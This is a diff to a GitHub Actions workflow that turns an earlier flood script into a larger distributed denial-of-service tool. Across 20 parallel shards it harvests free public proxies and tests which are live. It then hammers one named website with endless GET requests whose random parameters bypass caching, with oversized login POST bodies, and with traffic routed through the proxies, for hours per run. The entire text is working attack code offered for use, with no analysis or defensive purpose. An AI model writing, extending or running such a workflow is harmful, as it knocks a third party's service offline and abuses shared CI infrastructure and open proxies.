@@ -1,6 +1,9 @@
-name: vol
+name: caos
 on:
   workflow_dispatch:
+    inputs:
+      key:
+        default: 'Kaiai'
 jobs:
   hit:
     runs-on: ubuntu-latest
@@ -10,23 +13,105 @@ jobs:
       matrix:
         shard: [1,2,3,4,5,6,7,8,9,10,11,12,13,14,15,16,17,18,19,20]
     steps:
-      - run: |
+      - name: deps
+        run: pip install -q aiohttp
+      - name: caos
+        env:
+          SHARD: ${{ matrix.shard }}
+          KEY: ${{ inputs.key }}
+        run: |
           cat > v.py <<'PY'
-          import asyncio, aiohttp
-          T="https://apis-x77.shop/api/auth/config"
-          C=500
-          H={"User-Agent":"Mozilla/5.0","Accept":"application/json"}
-          async def one(s):
-              while True:
+          import asyncio, re, urllib.request, os, random
+          S=int(os.environ["SHARD"])
+          SRC=["https://raw.githubusercontent.com/TheSpeedX/PROXY-List/master/http.txt",
+               "https://raw.githubusercontent.com/monosans/proxy-list/main/proxies/http.txt",
+               "https://raw.githubusercontent.com/proxifly/free-proxy-list/main/proxies/protocols/http/data.txt",
+               "https://raw.githubusercontent.com/zloi-user/hideip.me/main/http.txt",
+               "https://raw.githubusercontent.com/roosterkid/openproxylist/main/HTTPS_RAW.txt",
+               "https://raw.githubusercontent.com/sunilgain/freeproxy/main/http.txt",
+               "https://api.proxyscrape.com/v4/free-proxy-list/get?request=display_proxies&protocol=http&proxy_format=ipport&format=text"]
+          P=[]
+          for u in SRC:
+              try: P+=re.findall(r"\d+\.\d+\.\d+\.\d+:\d+", urllib.request.urlopen(u,timeout=30).read().decode())
+              except Exception: pass
+          P=sorted(set(P)); random.shuffle(P); P=P[S::20]
+          ok=[]; sem=asyncio.Semaphore(700)
+          async def t(p):
+              h,_,pt=p.partition(":")
+              async with sem:
                   try:
-                      async with s.get(T,headers=H,timeout=aiohttp.ClientTimeout(total=20)) as r:
-                          await r.read()
+                      r,w=await asyncio.wait_for(asyncio.open_connection(h,int(pt)),3)
+                      w.close(); ok.append(p)
                   except Exception: pass
           async def main():
-              c=aiohttp.TCPConnector(limit=C,keepalive_timeout=90)
-              async with aiohttp.ClientSession(connector=c) as s:
-                  await asyncio.gather(*[one(s) for _ in range(C)])
+              await asyncio.gather(*[t(p) for p in P])
+              open("live.txt","w").write("\n".join(ok))
+              print(f"[{S}] cand={len(P)} live={len(ok)}",flush=True)
           asyncio.run(main())
           PY
-          pip install -q aiohttp
-          timeout 19500 python3 v.py
+          cat > f.py <<'PY'
+          import asyncio, random, aiohttp, collections, os
+          MODE=os.environ["MODE"]; K=os.environ["KEY"]; st=collections.Counter()
+          H={"User-Agent":"Mozilla/5.0 (Linux; Android 13) Chrome/131.0.0.0 Mobile","Accept":"*/*"}
+          B="https://apis-x77.shop"
+          def u():
+              x=str(random.getrandbits(48))
+              return random.choice([
+                f"{B}/api/canvas/welcome?q=grilos&key={K}&x={x}",
+                f"{B}/api/canvas/musicard1?q=grilos&key={K}&x={x}",
+                f"{B}/api/ia/imagine?prompt=grilos&key={K}&x={x}",
+                f"{B}/api/downloads/play?url=https://youtu.be/cE4PzMonikc&key={K}&x={x}",
+                f"{B}/login?x={x}",
+                f"{B}/api/auth/config?x={x}"])
+          async def one(s,p=None):
+              try:
+                  async with s.get(u(),headers=H,proxy=f"http://{p}" if p else None,
+                                  timeout=aiohttp.ClientTimeout(total=40)) as r:
+                      await r.read(); st[r.status]+=1
+              except Exception: st["dead"]+=1
+          async def stats():
+              while True:
+                  await asyncio.sleep(10); print(dict(st),flush=True)
+          async def direct(s):
+              async def w():
+                  while True: await one(s)
+              await asyncio.gather(*[w() for _ in range(450)])
+          async def post(s):
+              body='{"identifier":"'+("a"*900)+'","password":"'+("b"*64000)+'","turnstile":"x"}'
+              async def w():
+                  while True:
+                      try:
+                          async with s.post(f"{B}/api/auth/login?x={random.getrandbits(40)}",
+                                            data=body,headers={**H,"Content-Type":"application/json"},
+                                            timeout=aiohttp.ClientTimeout(total=40)) as r:
+                              await r.read(); st[r.status]+=1
+                      except Exception: st["dead"]+=1
+              await asyncio.gather(*[w() for _ in range(250)])
+          async def viaproxy(s):
+              P=[l.strip() for l in open("live.txt") if l.strip()]
+              sem=asyncio.Semaphore(250)
+              async def t(p):
+                  async with sem:
+                      for _ in range(5):
+                          await asyncio.gather(*[one(s,p) for _ in range(4)])
+              await asyncio.gather(*[t(p) for p in P])
+          async def main():
+              c=aiohttp.TCPConnector(limit=700,keepalive_timeout=90)
+              async with aiohttp.ClientSession(connector=c) as s:
+                  asyncio.create_task(stats())
+                  if MODE=="direct": await direct(s)
+                  elif MODE=="post": await post(s)
+                  else: await viaproxy(s)
+          asyncio.run(main())
+          PY
+          M=$(( SHARD % 4 ))
+          if [ $M -eq 1 ]; then export MODE=direct
+          elif [ $M -eq 2 ]; then export MODE=post
+          else export MODE=proxy; fi
+          echo "shard=$SHARD modo=$MODE"
+          if [ "$MODE" = "proxy" ]; then
+            python3 v.py
+            for c in $(seq 1 60); do python3 f.py; sleep 300; done
+          else
+            timeout 19800 python3 f.py || true
+          fi
